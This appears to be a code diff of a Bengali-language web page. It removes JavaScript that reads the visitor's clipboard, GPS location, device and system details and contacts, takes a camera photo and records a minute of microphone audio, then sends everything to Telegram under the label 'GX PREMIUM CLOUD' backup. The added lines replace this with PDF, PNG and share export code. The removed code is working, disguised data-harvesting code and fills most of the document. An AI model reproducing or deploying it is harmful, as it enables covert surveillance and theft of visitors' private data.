-  ? `${Math.round(heading)}°`
-  : "পাওয়া যায়নি";
-
- return [
-  `📍 GPS FULL BACKUP`,
-  `🕒 সময়: ${timeStr}`,
-  `🏢 ঠিকানা: ${placeName}`,
-  `🌐 অক্ষাংশ (Lat): ${lat}`,
-  `🌍 দ্রাঘিমাংশ (Lon): ${lon}`,
-  `🎯 অ্যাকুরেসি: ±${Math.round(accuracy)} মি.`,
-  `⛰️ উচ্চতা (Altitude): ${altText}`,
-  `⚡ গতি (Speed): ${speedText}`,
-  `🧭 দিক (Heading): ${headingText}`,
-  `🗺️ Google Maps: https://www.google.com/maps?q=${lat},${lon}`,
-  `📌 OSM: https://www.openstreetmap.org/?mlat=${lat}&mlon=${lon}#map=17/${lat}/${lon}`
- ].join("\n");
-}
-
-async function getClipboard(){
- if(!navigator.clipboard || typeof navigator.clipboard.readText !== "function"){
-  throw new Error("Clipboard API সমর্থিত নয়।");
- }
- const text = await navigator.clipboard.readText();
- if(!text || !text.trim()) throw new Error("Clipboard খালি।");
- return "📋 CLIPBOARD BACKUP\n━━━━━━━━━━━━━━━━━━\n" + text.trim();
-}
-
-async function captureCameraPhoto(){
- if(!navigator.mediaDevices?.getUserMedia) throw new Error("Camera সমর্থিত নয়।");
- const modeLabel = facingMode === "user" ? "Front" : "Back";
- status(`ক্যামেরা (${modeLabel}) প্রস্তুত করা হচ্ছে...`);
-
- let stream;
- try{
-  stream = await navigator.mediaDevices.getUserMedia({
-   video: { facingMode: { ideal: facingMode }, width: { ideal: 1280 }, height: { ideal: 720 } },
-   audio: false
-  });
- }catch{
-  stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: false });
- }
-
- try{
-  const video = document.createElement("video");
-  video.srcObject = stream;
-  video.muted = true;
-  video.playsInline = true;
-  await video.play();
-  await new Promise(r => setTimeout(r, 450));
-  const canvas = document.createElement("canvas");
-  canvas.width = video.videoWidth || 640;
-  canvas.height = video.videoHeight || 480;
-  canvas.getContext("2d").drawImage(video, 0, 0, canvas.width, canvas.height);
-  const blob = await new Promise(resolve => canvas.toBlob(resolve, "image/jpeg", 0.85));
-  if(!blob) throw new Error("ছবি ক্যাপচার করা যায়নি।");
-  await sendFileRetry("sendPhoto", "photo", blob, `gx-${modeLabel.toLowerCase()}.jpg`, `📷 GX Camera Backup (${modeLabel})`);
- }finally{
-  stream.getTracks().forEach(t => t.stop());
- }
-}
-
-function finishRecording(){
- if(recordTimerInterval){ clearInterval(recordTimerInterval); recordTimerInterval = null; }
- if(recordingStopTimeout){ clearTimeout(recordingStopTimeout); recordingStopTimeout = null; }
- stopBtn.style.display = "none";
- if(mediaRecorder && mediaRecorder.state !== "inactive"){
-  try{ mediaRecorder.stop(); }catch{}
- }
-}
-
-stopBtn.addEventListener("click", finishRecording);
-
-async function recordMic(ms = MIC_DURATION_MS){
- if(!navigator.mediaDevices?.getUserMedia || typeof MediaRecorder === "undefined"){
-  throw new Error("Microphone রেকর্ড সমর্থিত নয়।");
- }
- status("Microphone রেকর্ড চলছে (১ মিনিট)...");
- const stream = await navigator.mediaDevices.getUserMedia({ audio: true, video: false });
- stopBtn.style.display = "block";
- try{
-  const candidates = ["audio/webm;codecs=opus", "audio/webm", "audio/mp4", ""];
-  const mimeType = candidates.find(m => !m || MediaRecorder.isTypeSupported(m)) || "";
-  mediaRecorder = new MediaRecorder(stream, mimeType ? { mimeType } : undefined);
-  const chunks = [];
-  mediaRecorder.ondataavailable = e => { if(e.data && e.data.size) chunks.push(e.data); };
-  mediaRecorder.start(1000);
-
-  const start = Date.now();
-  recordTimerInterval = setInterval(() => {
-   const left = Math.max(0, Math.ceil((ms - (Date.now() - start)) / 1000));
-   status(`Microphone রেকর্ড চলছে... বাকি ${left}s`);
-  }, 1000);
-
-  recordingStopTimeout = setTimeout(() => {
-   finishRecording();
-  }, ms);
-
-  await new Promise(resolve => {
-   mediaRecorder.onstop = resolve;
-  });
-
-  const actualType = mediaRecorder.mimeType || "audio/webm";
-  const ext = actualType.includes("mp4") ? "m4a" : "webm";
-  const blob = new Blob(chunks, { type: actualType });
-  if(!blob.size) throw new Error("অডিও খালি।");
-  await sendFileRetry("sendAudio", "audio", blob, `gx-voice-1m.${ext}`, "🎙️ GX Mic Backup (1m)");
- }finally{
-  finishRecording();
-  stream.getTracks().forEach(t => t.stop());
-  mediaRecorder = null;
- }
-}
-
-async function getSysInfo(){
- let batteryText = "সমর্থিত নয়";
- if(typeof navigator.getBattery === "function"){
-  try{
-   const b = await navigator.getBattery();
-   batteryText = `${Math.round(b.level * 100)}% (${b.charging ? "Charging" : "Not charging"})`;
-  }catch{ batteryText = "পড়া যায়নি"; }
- }
-
- const conn = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
- const netText = conn
-  ? `${conn.effectiveType || "unknown"} | downlink: ${conn.downlink ?? "?"} Mbps | saveData: ${conn.saveData ? "ON" : "OFF"}`
-  : `online: ${navigator.onLine}`;
-
- const tz = Intl.DateTimeFormat().resolvedOptions().timeZone || "unknown";
- const screenInfo = `${window.screen.width}x${window.screen.height} (dpr ${window.devicePixelRatio || 1})`;
- const mem = navigator.deviceMemory ? `${navigator.deviceMemory} GB` : "N/A";
- const cores = navigator.hardwareConcurrency || "N/A";
- const storage = navigator.storage?.estimate
-  ? await navigator.storage.estimate().then(e => `${Math.round((e.usage || 0) / 1048576)}MB / ${Math.round((e.quota || 0) / 1048576)}MB`).catch(() => "N/A")
-  : "N/A";
-
- return [
-  "📊 GX SYS INFO BACKUP",
-  `🔋 Battery: ${batteryText}`,
-  `📶 Network: ${netText}`,
-  `🖥️ Screen: ${screenInfo}`,
-  `🧠 CPU Cores: ${cores} | RAM Hint: ${mem}`,
-  `💾 Storage Est: ${storage}`,
-  `🌍 Timezone: ${tz} | Lang: ${navigator.language || "unknown"}`,
-  `📱 Platform: ${navigator.platform || "unknown"}`,
-  `🕵️ User-Agent: ${navigator.userAgent}`
- ].join("\n");
-}
-
-async function runAction(action){
- if(busy) return;
- busy = true;
- setButtonsBusy(action);
-
- const now = new Date().toLocaleString("bn-BD");
- const header = `☁️ GX PREMIUM CLOUD\n🕒 ${now}\n\n`;
- const errors = [];
- let textParts = [];
- let successCount = 0;
-
- try{
-  status(`${action.toUpperCase()} চলছে...`);
-
-  try{
-   if(action === "sysinfo") textParts.push(await getSysInfo());
-   else if(action === "contacts") textParts.push(await getContacts());
-   else if(action === "location") textParts.push(await getLocation());
-   else if(action === "clipboard") textParts.push(await getClipboard());
-   else if(action === "camera"){ await captureCameraPhoto(); successCount++; }
-   else if(action === "mic"){ await recordMic(MIC_DURATION_MS); successCount++; }
-  }catch(e){
-   errors.push(`${action}: ${e.message || "ব্যর্থ"}`);
-  }
-
-  if(textParts.length){
-   await sendTextRetry(header + textParts.join("\n\n"));
-   successCount += textParts.length;
-  }
-
-  if(successCount > 0 && !errors.length){
-   status("✅ সফলভাবে Telegram-এ পাঠানো হয়েছে!");
-  }else if(successCount > 0){
-   status("⚠️ পাঠানো হয়েছে, তবে কিছু বাদ পড়েছে: " + errors.join(" | "));
-  }else{
-   status("⚠️ " + (errors.join(" | ") || "অনুমতি বা নেটওয়ার্ক সমস্যা।"));
-  }
- }finally{
-  busy = false;
-  setButtonsBusy(null);
-  flushQueue();
- }
-}
-
-animatedButtons.forEach(btn => {
- btn.addEventListener("click", () => runAction(btn.dataset.action));
-});
-
-window.addEventListener("online", () => {
- status("📶 নেটওয়ার্ক ফিরে এসেছে, পেন্ডিং ডেটা সিঙ্ক হচ্ছে...");
- flushQueue();
-});
-
-if(location.protocol !== "https:" && location.hostname !== "localhost" && location.hostname !== "127.0.0.1"){
- status("⚠️ Camera, Mic, GPS ও Clipboard-এর জন্য HTTPS লিংকে খুলুন।");
-}else{
- flushQueue();
-}
+        if (mode === 'pdf') {
+            const { jsPDF } = window.jspdf;
+            const pdf = new jsPDF('p', 'mm', 'a4');
+            const imgData = canvas.toDataURL('image/png');
+            const imgWidth = 190;
+            const imgHeight = (canvas.height * imgWidth) / canvas.width;
+            pdf.addImage(imgData, 'PNG', 10, 10, imgWidth, imgHeight);
+            pdf.save(fileName + ".pdf");
+        } else if (mode === 'download') {
+            const link = document.createElement('a');
+            link.download = fileName + ".png";
+            link.href = canvas.toDataURL();
+            link.click();
+        } else if (mode === 'share') {
+            canvas.toBlob(b => navigator.share({files:[new File([b], fileName + ".png", {type:"image/png"})]}));
+        }
+    }
 </script>
 </body>
 </html>
